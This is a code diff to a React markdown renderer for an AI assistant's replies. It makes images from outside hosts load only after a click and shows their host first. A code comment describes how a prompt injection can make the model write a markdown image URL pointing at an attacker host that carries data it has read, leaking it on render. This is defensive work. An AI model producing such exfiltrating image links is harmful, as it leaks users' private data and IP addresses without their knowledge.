@@ -1,4 +1,4 @@
-import { useRef } from 'react';
+import { useRef, useState } from 'react';
 import ReactMarkdown from 'react-markdown';
 import remarkGfm from 'remark-gfm';
 import remarkMath from 'remark-math';
@@ -9,6 +9,8 @@ import 'katex/dist/katex.min.css';
 import {
   Body1,
   Body1Strong,
+  Button,
+  Caption1,
   Link,
   Subtitle1,
   Subtitle2,
@@ -21,7 +23,9 @@ import {
   makeStyles,
   tokens,
 } from '@fluentui/react-components';
+import { ImageRegular } from '@fluentui/react-icons';
 import { slugForHeading } from '@primnox/ui';
+import { API } from '../lib/crs';
 import { CodeBlock } from './CodeBlock';
 import { DiagramBlock } from './DiagramBlock';
 
@@ -137,6 +141,34 @@ const SANITIZE_SCHEMA = {
   },
 };
 
+/* An image in a reply is fetched only when the person asks for it — unless it
+ * is Primnox's own (an asset the backend serves) or inline data.
+ *
+ * A reply is untrusted text. A prompt injection can have the model write
+ * ![](https://attacker/?q=<anything it has read>), and an <img> fetches that
+ * the moment it renders: the data leaves, with the person's IP, and nothing on
+ * screen says so. A click is the consent, and the host is shown before it. */
+function ReplyImage({ src, alt, className }: { src?: string; alt?: string; className: string }) {
+  const [load, setLoad] = useState(false);
+  const own = !src || src.startsWith('data:image/') || src.startsWith(`${API}/`);
+  if (!src) return null;
+  if (own || load) return <img src={src} alt={alt ?? ''} loading="lazy" className={className} />;
+  let host = src;
+  try {
+    host = new URL(src).host;
+  } catch {
+    /* not a URL anything will load anyway */
+  }
+  return (
+    <span style={{ display: 'inline-flex', alignItems: 'center', gap: tokens.spacingHorizontalS, margin: `${tokens.spacingVerticalXS} 0` }}>
+      <Button size="small" appearance="outline" icon={<ImageRegular />} onClick={() => setLoad(true)}>
+        Show image{alt ? `: ${alt}` : ''}
+      </Button>
+      <Caption1>from {host}</Caption1>
+    </span>
+  );
+}
+
 /* react-markdown hands heading children as React nodes; the id has to be
  * derived from the visible text, matching extractOutline's plain-string view
  * of the same heading. */
@@ -232,7 +264,7 @@ export function MarkdownMessage({ text, turnId, streaming = false }: { text: str
               </Link>
             );
           },
-          img: ({ src, alt }) => <img src={src} alt={alt ?? ''} loading="lazy" className={styles.image} />,
+          img: ({ src, alt }) => <ReplyImage src={src} alt={alt} className={styles.image} />,
           kbd: ({ children }) => <kbd className={styles.kbd}>{children}</kbd>,
           details: ({ children }) => <details className={styles.details}>{children}</details>,
           section: ({ children, className }) => (
